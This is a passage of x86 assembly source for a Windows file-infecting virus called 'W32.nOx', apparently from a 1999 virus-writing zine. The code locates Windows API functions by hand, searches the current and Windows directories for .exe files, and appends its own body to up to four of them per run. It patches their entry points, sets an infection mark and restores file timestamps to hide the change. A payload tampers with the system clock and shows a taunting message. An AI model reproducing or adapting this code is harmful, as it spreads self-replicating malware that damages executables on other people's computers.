+    	mov esi, ebx					
+
+    MatchByte:
+    	cmpsb
+    	jne NextOne					
+    	cmp byte ptr [esi], 0				; did the entire string
+    	je GotIt					; match ?
+    	jmp MatchByte
+
+    NextOne:
+    	inc cx						
+    	add dword ptr [ebp+offset AONindex], 4		; get next namepointer
+    	mov esi, [ebp+offset AONindex]			; in table (4 dwords)
+    	mov edi, [esi]					
+    	add edi, [ebp+offset kernel32address]		; align with kernelbase
+    	jmp TryAgain
+
+    GotIt:
+    	shl ecx, 1					
+    	mov esi, [ebp+offset addressofordinals]		; ordinal = nameindex *
+    	add esi, ecx					; size of ordinal entry
+    	xor eax, eax					; + ordinal table base
+    	mov ax, word ptr [esi]				
+    	shl eax, 2					; address of function =
+    	mov esi, [ebp+offset addressoffunctions]	; ordinal * size of
+    	add esi, eax					; entry of address 
+    	mov edi, dword ptr [esi]			; table + base of 
+    	add edi, [ebp+ offset kernel32address]		; addresstable
+    	mov [ebp+offset AGetProcAddressA], edi		; save GPA address
+
+    GetUser32Base:
+	lea eax, [ebp + offset user32]			; get user32.dll
+	push eax					; base address
+	lea eax, [ebp + offset AGetModuleHandle]	; with GMH api
+	call GETAPI
+	or eax, eax					
+	jnz GetMessageBoxApi				
+
+    LoadLibrary:
+	lea eax, [ebp + offset user32]			; not found, then
+	push eax					; load the dll
+	lea eax, [ebp + offset ALoadLibrary]		; first
+	call GETAPI					; try to get the 
+	jmp GetUser32Base				; base again
+
+    GetMessageBoxApi:
+	lea ebx, [ebp + offset AMessageBox]		; find address of
+	push ebx					; MessageBox api
+	push eax
+	call [ebp + offset AGetProcAddressA]		
+	mov [ebp + offset AMessageBoxA], eax		; and save it
+	ret	
+  
+GET_API_ADDRESSES endp
+
+;****************************************************************************;
+;(PROC)=======================[ get api address ]============================;
+;****************************************************************************;
+
+GETAPI proc near
+
+	push eax					
+	push dword ptr [ebp+ offset kernel32address]	; load kernelbase
+	call [ebp + offset AGetProcAddressA]		; and get api address
+	jmp eax						; call the api
+	ret						; return
+	 
+GETAPI endp
+
+;****************************************************************************;
+;(PROC)==========================[ choose dir ]==============================;
+;****************************************************************************;
+
+CHOOSE_DIR proc near
+
+    InfectCurrentDir:
+	call FIND_FILE					; infect current dir
+
+    GetWindowsDir:
+	push 128h					; size of dirstring		
+	lea eax, [ebp + offset windir]			; save it here
+	push eax
+	lea eax, [ebp + offset AGetWindowsDirectory]	; get windows dir
+	call GETAPI
+
+    SetWindowsDir:	
+	lea eax, [ebp + offset windir]			; change to windir
+	push eax
+	lea eax, [ebp + offset ASetCurrentDirectory]	
+	call GETAPI
+	call FIND_FILE					; infect windir
+	ret
+
+CHOOSE_DIR endp
+
+;****************************************************************************;
+;(PROC)=========================[ find file ]================================;
+;****************************************************************************;
+
+FIND_FILE proc near
+		
+    SearchFile:
+	mov byte ptr [ebp+offset infectionnumber], 4    ; infect 4 files
+	mov byte ptr [ebp+ offset infectionflag], 0    	; zero out infectflag	
+	lea edi, [ebp + offset win32finddata]		; point to win32find
+	lea eax, [ebp + offset win32finddata]		; data string
+	push eax
+	lea eax, [ebp + offset exestring]		; look for .exe files
+	push eax
+	lea eax, [ebp + offset AFindFirstFile]		; find the first file
+	call GETAPI
+
+	inc eax						; if no file is found
+        jz EndSearch                                   	; eax = 0fffffffh
+	dec eax						; else eax = file 
+	push eax					; handle
+	jmp GoInfectIt
+
+    FindAnotherFile:
+	pop eax
+	push eax
+	lea edi, [ebp + offset win32finddata] 
+	push edi
+	push eax
+	lea eax, [ebp + offset AFindNextFile]		; find another file
+	call GETAPI
+	cmp eax, 0
+	je AllDone
+
+    GoInfectIt:
+	mov ecx, dword ptr [ebp + win32finddata + 20h]	; ecx = filesize
+	mov [ebp + offset filesize], ecx		; save the filesize
+	add ecx, Leap - Start + 1000h			; filesize + virus
+	mov [ebp + offset memory], ecx			; +workspace=memory
+
+	call INFECT_FILE
+
+    InfectionSucceeded:
+	cmp byte ptr [ebp + offset infectionflag], 1	; file infected ?
+	jne InfectNextOne	
+	dec byte ptr [ebp+offset infectionnumber]	; one less to go
+	mov byte ptr [ebp+ offset infectionflag], 0	; reset flag
+
+    InfectNextOne:
+	cmp byte ptr [ebp+offset infectionnumber], 0	; infected enough?
+	jne FindAnotherFile
+
+    AllDone:
+	pop eax
+
+    EndSearch:
+	ret
+
+FIND_FILE endp
+
+;****************************************************************************;
+;(PROC)========================[ infect file ]===============================;
+;****************************************************************************;
+
+INFECT_FILE proc near
+
+     SetAttributesToNormal:
+	push 80h	
+	lea esi, dword ptr [ebp + win32finddata + 2ch]	; esi = filename				
+	push esi					
+	lea eax, [ebp + offset ASetFileAttributes]	
+	call GETAPI
+	
+     OpenFile:
+	push 0						; template handle=0
+	push 20h					; attributes=any file
+	push 3						; type= existing file
+	push 0						; security option = 0
+	push 1						; shared for read
+	push 80000000h or 40000000h			; generic read write
+	push esi					; offset file name
+	lea eax, [ebp+offset ACreateFile]
+	call GETAPI
+
+	mov [ebp + offset filehandle], eax
+	cmp eax, -1
+	je InfectionError
+
+;-------------------------------[ map file ]---------------------------------;
+
+    CreateFileMapping:					; allocates the memory
+	push 0						; filename handle = 0
+	push dword ptr [ebp+ offset memory]		; max size = memory
+	push 0						; minumum size = 0
+	push 4						; read / write access
+	push 0						; sec. attrbs= default
+	push dword ptr [ebp + offset filehandle]
+	lea eax, [ebp + offset ACreateFileMapping]
+	call GETAPI					; eax = new map handle
+
+	mov [ebp + offset maphandle], eax
+	or eax, eax
+	jz CloseFile					
+
+    MapViewOfFile:
+	push dword ptr [ebp + offset memory]		; memory to map
+	push 0						; file offset
+	push 0						; file offset
+	push 2						; file map write mode
+	push eax					; file map handle
+	lea eax, [ebp + offset AMapViewOfFile]		; ok map the file
+	call GETAPI
+
+	or eax, eax
+	jz CloseMap
+	mov esi, eax					; esi= base of map
+	mov [ebp + offset mapaddress], esi		; save that base
+
+    DoSomeChecks:
+	cmp word ptr [esi], 'ZM'			; an exe file?
+	jne UnmapView	
+	cmp word ptr [esi + 38h], 'dd'			; already infected?
+	je UnmapView
+
+    OkGo:
+	mov ebx, dword ptr [esi + 3ch]			
+	cmp ebx, 200h
+	ja UnmapView
+	add ebx, esi
+	cmp word ptr [ebx], 'EP'			; is it a PE file ?
+	jne UnmapView
+		
+	mov [ebp + offset PEheader], ebx		; save ra PE header
+	mov esi, ebx
+	mov eax, [esi + 28h]
+	mov [ebp + offset oldip], eax			; save old ip
+	mov eax, [esi + 34h]
+	mov [ebp + offset imagebase], eax		; save imagebase
+	
+;------------------------------[ append section ]----------------------------;
+
+    LocateBeginOfLastSection:
+	mov ebx, [esi + 74h]				; no of dir entries	
+	shl ebx, 3					; * size of entries
+	xor eax, eax					
+	mov ax, word ptr [esi + 6h]			; no of sections
+	dec eax						; (we want the last-1
+	mov ecx, 28h					; sectionheader)
+	mul ecx						; * header size
+	add esi, 78h					; now esi points to
+	add esi, ebx					; begin of last 
+	add esi, eax					; section's header
+
+    ChangeLastSectionHeader:
+	or dword ptr [esi + 24h], 00000020h or 20000000h or 80000000h 
+
+    NewPhysicalSize:
+	mov eax, dword ptr [esi+10h]			; old phys size
+	add eax, Leap-Start
+	mov dword ptr [esi+10h], eax  			; save it
+
+    VirtualSizeCheck:
+	mov edi, dword ptr [esi + 8h]			; get old 
+	cmp eax, edi					; virtualsize
+        jge NewVirtualSize
+
+    VirtualSizeIsVirtual:
+	add edi, Leap-Start
+	mov eax, edi
+
+    NewVirtualSize:
+	mov ecx, [ebp + offset PEheader]
+	mov ecx, [ecx + 38h]
+	div ecx						; and align it to
+	inc eax						; the sectionalign
+	mul ecx
+	mov [esi + 8h], eax				; save new value
+
+    NewAlignedImageSize:
+	mov eax, dword ptr [esi + 0ch]			; get virtual offset	
+	add eax, dword ptr [esi + 8h]			; + new virtual size
+	mov [ebp+ imagesize], eax			; = new imagesize
+
+    NewAlignedFileSize:
+	mov eax, dword ptr [esi+10h]			; get new phys size
+	add eax, dword ptr [esi + 14h]			; add offset of phys
+	mov [ebp + offset filesize], eax		; size = filesize
+
+    CalculateNewIp:
+	mov eax, dword ptr [esi+10h]			; new phys size	
+	add eax, dword ptr [esi + 0ch]			; + virtual offset
+	sub eax, Leap - Start				; - virussize
+	mov [ebp + newip], eax				; new ip
+
+    CopyVirusToEndOfFile:
+	mov edi, dword ptr [esi+10h]			; new phys size	
+	sub edi, Leap-Start	
+	add edi, [ebp + offset mapaddress]		; mapaddress
+	add edi, [esi + 14h]				; add raw data offset
+	lea esi, [ebp + Start]				; copy virus
+	mov ecx, (Leap-Start)/4 + 4
+	cld
+	rep movsd
+
+    UpdatePEHeaderWithChanges:
+	mov esi, dword ptr [ebp + offset mapaddress]	
+	mov word ptr [esi + 38h], 'dd'			; set infectionmark
+	mov esi, dword ptr [ebp + offset PEheader]	
+	mov eax, dword ptr [ebp + offset newip]		
+	mov [esi + 28h], eax				; set new ip
+	mov eax, [ebp + offset imagesize]		
+	mov [esi + 50h], eax				; set new imagesize
+
+    SetInfectionFlag:
+	mov byte ptr [ebp + offset infectionflag], 1	; set infectionflag
+
+    UnmapView:
+	push dword ptr [ebp + offset mapaddress]
+	lea eax, [ebp + AUnmapViewOfFile]
+	call GETAPI
+
+    CloseMap:
+	push dword ptr [ebp + offset maphandle]
+	lea eax, [ebp + ACloseHandle]
+	call GETAPI
+
+  	push 0
+	push 0
+	push dword ptr [ebp + offset filesize]
+	push dword ptr [ebp + offset filehandle]
+	lea eax, [ebp + offset ASetFilePointer]
+	call GETAPI
+
+	push dword ptr [ebp + offset filehandle]
+	lea eax, [ebp + offset ASetEndOfFile]
+	call GETAPI
+
+;--------------------------------[ close file ]------------------------------;
+
+    CloseFile:
+	
+	lea eax, [ebp + offset win32finddata + 14h]
+	push eax	
+	lea eax, [ebp + offset win32finddata + 0ch]
+	push eax
+	lea eax, [ebp + offset win32finddata + 4h]
+	push eax
+	push dword ptr [ebp+ offset filehandle]
+	lea eax, [ebp + ASetFileTime]
+	call GETAPI
+
+	push dword ptr [ebp+ offset filehandle]
+	lea eax, [ebp +offset ACloseHandle]
+	call GETAPI
+
+    InfectionError:
+	push dword ptr [ebp + offset win32finddata]
+	lea eax, dword ptr [ebp + win32finddata + 2ch]	
+	push eax
+	lea eax, [ebp + offset ASetFileAttributes]
+	call GETAPI
+	ret
+
+INFECT_FILE endp
+
+;****************************************************************************;
+;(PROC)===========================[ payload ]================================;
+;****************************************************************************;
+
+MSGBOX proc near
+
+	lea eax, [ebp + offset yourtime]
+	push eax
+	lea eax, [ebp + offset AGetSystemTime]
+	call GETAPI
+
+	cmp word ptr [ebp + offset yourtime.wHour], 23d
+	jb NextTimeCheck
+	jmp ChangeTime
+
+    NextTimeCheck:
+	cmp word ptr [ebp + offset yourtime.wHour], 6d
+	jge SkipIt
+
+    BoxCheck:
+	cmp word ptr [ebp + offset yourtime.wHour], 2d
+	je MsgBox
+
+    ChangeTime:
+	mov word ptr [ebp + offset yourtime.wHour], 22d
+	lea eax, [ebp + offset yourtime]
+	push eax
+	lea eax, [ebp + offset ASetSystemTime]
+	call GETAPI	
+	jmp SkipIt
+
+    MsgBox:
+	push 1000h                             	
+    	lea eax, [ebp +  offset windowtitle]	
+	push eax
+    	lea eax, [ebp + offset string]
+	push eax
+    	push 0                                 	
+    	call dword ptr [ebp + AMessageBoxA]   	
+        jmp ChangeTime
+
+    SkipIt:
+	ret
+
+MSGBOX endp
+
+;****************************************************************************;
+;(PROC)=============================[ data ]=================================;
+;****************************************************************************;
+  
+    kernel32address dd 0
+
+    user32 db "USER32.dll",0
+    numberofnames dd ?
+    addressoffunctions dd ?
+    addressofnames dd ?
+    addressofordinals dd ?
+    AONindex dd ?
+    AGetProcAddress db "GetProcAddress", 0	
+    AGetProcAddressA dd 0			
+    AMessageBox db "MessageBoxA",0
+    AMessageBoxA dd 0
+    AFindFirstFile db "FindFirstFileA",0
+    ACreateFile	db "CreateFileA",0
+    ASetCurrentDirectory db "SetCurrentDirectoryA",0
+    ASetFileAttributes db "SetFileAttributesA",0
+    ACreateFileMapping db "CreateFileMappingA",0
+    AMapViewOfFile db "MapViewOfFile",0
+    AUnmapViewOfFile db "UnmapViewOfFile",0
+    ACloseHandle db "CloseHandle",0
+    ASetFilePointer db "SetFilePointer",0
+    ASetEndOfFile db "SetEndOfFile",0
+    AGetModuleHandle db "GetModuleHandleA",0
+    ASetFileTime db "SetFileTime",0
+    ALoadLibrary db "LoadLibraryA",0
+    AFindNextFile db "FindNextFileA",0
+    AGetSystemTime db "GetSystemTime",0
+    ASetSystemTime db "SetSystemTime",0
+    AGetWindowsDirectory db "GetWindowsDirectoryA",0
+
+    win32finddata db 104h dup(0)
+    exestring db "*.exe",0
+    windir db 104h dup(0)
+    infectionnumber db 4
+
+    maphandle dd 0
+    mapaddress dd 0
+    memory dd 0
+    imagebase dd 0
+    imagesize dd 0
+    filealign dd 0
+    sectionalign dd 0
+    filehandle dd 0
+    filesize dd 0
+    PEheader dd 0
+    oldip dd offset ExitFirstGen
+    newip dd 0
+    infectionflag db 0
+
+    virusname db "W32.nOx", 0
+    virusauthor db "f0re [lz0]", 0
+    virustheme db "Computers know nOx, not night.",0
+
+    string db "Dont you think that it is time to go to bed ? ", 0
+    windowtitle db "W32.nOx by f0re [lz0]", 0
+
+    SYSTEMTIME STRUC
+    	    wYear dw 0
+	    wMonth dw 0
+	    wDayOfWeek dw 0
+	    wDay dw 0
+	    wHour dw 0
+	    wMinute dw 0
+	    wSecond dw 0
+	    wMilliseconds dw 0
+    SYSTEMTIME ENDS
+
+    yourtime SYSTEMTIME <>
+
+;****************************************************************************;
+
+    Leap:
+
+.code
+
+    ExitFirstGen:
+	push 0
+        call ExitProcess
+
+end Start
+end
+=-=[EOF]=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=-=[LineZer0 Network 99]=-=
  
